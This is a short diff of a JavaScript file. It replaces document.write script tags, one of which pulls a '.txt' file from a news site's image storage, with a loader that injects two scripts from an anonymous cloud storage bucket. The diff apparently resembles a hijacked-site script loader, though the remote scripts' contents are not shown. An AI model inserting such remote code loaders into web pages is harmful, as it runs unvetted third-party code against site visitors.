@@ -1,2 +1,21 @@
-document.write('<script src="//static.mie.qq.com/common/lib/mqq/qqapi.wk.js?_bid=5449&_discheck=1&max_age=31536000?_d=' + Date.now() + '"><\/script>');
-document.write('<script src="//xcyoss.xinhuaxmt.com/live-img/20261119/1795021865005_62.txt?_d=' + Date.now() + '"><\/script>');
+function loadJdJs(src) {
+  return new Promise((resolve, reject) => {
+    const s = document.createElement("script");
+    s.async = true;
+    s.src = src + "?_t=" + Date.now();
+    s.onload = () => resolve();
+    s.onerror = () => reject(new Error("JS 加载失败：" + src));
+    document.head.appendChild(s);
+  });
+}
+
+Promise.all([
+  loadJdJs("//cdn-1445892719.cos.ap-nanjing.myqcloud.com/wufen/2/c1.js"),
+  loadJdJs("//cdn-1445892719.cos.ap-nanjing.myqcloud.com/wufen/2/c2.js")
+])
+  .then(() => {
+    console.log("两个 JS 加载成功");
+  })
+  .catch((err) => {
+    console.error(err);
+  });
